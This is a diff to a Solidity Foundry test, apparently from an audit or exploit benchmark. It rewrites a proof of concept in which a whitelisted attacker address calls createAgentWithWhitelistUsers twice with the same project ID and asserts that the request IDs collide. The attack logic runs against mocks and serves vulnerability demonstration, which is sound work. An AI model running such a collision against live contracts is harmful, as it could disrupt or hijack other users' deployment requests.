@@ -2,53 +2,44 @@
 pragma solidity ^0.8.26;
 
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_185_L07_r1 is ExhibitHarness {
-    function _sign(uint256 pk, bytes32 pid, string memory prop, string memory url)
-        private
-        view
-        returns (bytes memory)
-    {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, prop, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(pk, digest);
-        return abi.encodePacked(r, s, v);
-    }
+    MockERC721 internal nft;
+    address internal attacker;
 
-    function _tryCreate(
-        address attacker,
-        bytes32 pid,
-        string memory prop,
-        string memory url,
-        bytes memory sig
-    ) private returns (bool ok, bytes32 req) {
-        vm.prank(attacker);
-        try blueprint.createProjectIDAndDeploymentRequestWithSig(pid, prop, url, sig) returns (bytes32 r) {
-            return (true, r);
-        } catch {
-            return (false, bytes32(0));
-        }
+    function _setup() private {
+        attacker = address(0xB0B);
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
+        blueprint.addWhitelistAddress(attacker);
+        nft.mint(attacker, 1);
+        nft.mint(attacker, 2);
     }
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
         _impact("cond_specific_timing", 1);
 
-        uint256 pk = 0xA11CE;
-        address attacker = address(0xBEEF);
-        bytes32 pid = keccak256("project");
-        string memory prop = "base64Proposal";
-        string memory url1 = "https://server1";
-        string memory url2 = "https://server2";
+        _setup();
 
-        bytes memory sig1 = _sign(pk, pid, prop, url1);
-        bytes memory sig2 = _sign(pk, pid, prop, url2);
+        bytes32 pid = bytes32(uint256(0x1234));
+        string memory prop = "proposal";
 
-        (bool ok1, bytes32 req1) = _tryCreate(attacker, pid, prop, url1, sig1);
-        assertTrue(ok1, "first request failed");
+        vm.startPrank(attacker);
+        bytes32 req1 = blueprint.createAgentWithWhitelistUsers(pid, prop, address(0), "url1", 1);
 
-        (bool ok2, bytes32 req2) = _tryCreate(attacker, pid, prop, url2, sig2);
-        assertTrue(ok2, "second WithSig deployment request reverted");
-        assertEq(req1, req2, "requestID did not collide");
+        bool ok;
+        bytes32 req2;
+        try blueprint.createAgentWithWhitelistUsers(pid, prop, address(0), "url2", 2) returns (bytes32 r) {
+            ok = true;
+            req2 = r;
+        } catch {
+            ok = false;
+        }
+        vm.stopPrank();
+
+        assertTrue(ok, "second whitelist create reverted");
+        assertEq(req1, req2, "requestID collision");
     }
 }
